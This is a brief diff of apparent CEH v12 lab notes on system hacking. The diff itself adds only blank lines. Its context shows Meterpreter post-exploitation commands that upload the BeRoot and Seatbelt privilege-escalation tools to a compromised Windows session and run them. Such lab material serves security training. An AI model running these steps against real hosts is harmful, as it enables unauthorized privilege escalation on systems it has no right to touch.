@@ -126,11 +126,13 @@ sessions -i 1
 getuid
 
 # Copy "BeRoot" folder on Windows 11 "e:\CEH-Tools\CEHv12\Module 06 System Hacking\Privilege Escalation Tools\BeRoot" to Parrot Security "Desktop" folder.
+
 upload /home/attacker/Desktop/BeRoot/beRoot.exe
 shell
 beRoot.exe
 
 # Copy "Seatbelt.exe" on Windows 11 "e:\CEH-Tools\CEHv12\Module 06 System Hacking\Github Tools\" to Parrot Security "Desktop" folder.
+
 upload /home/attacker/Desktop/Seatbelt.exe
 shell
 Seatbelt.exe -group=system
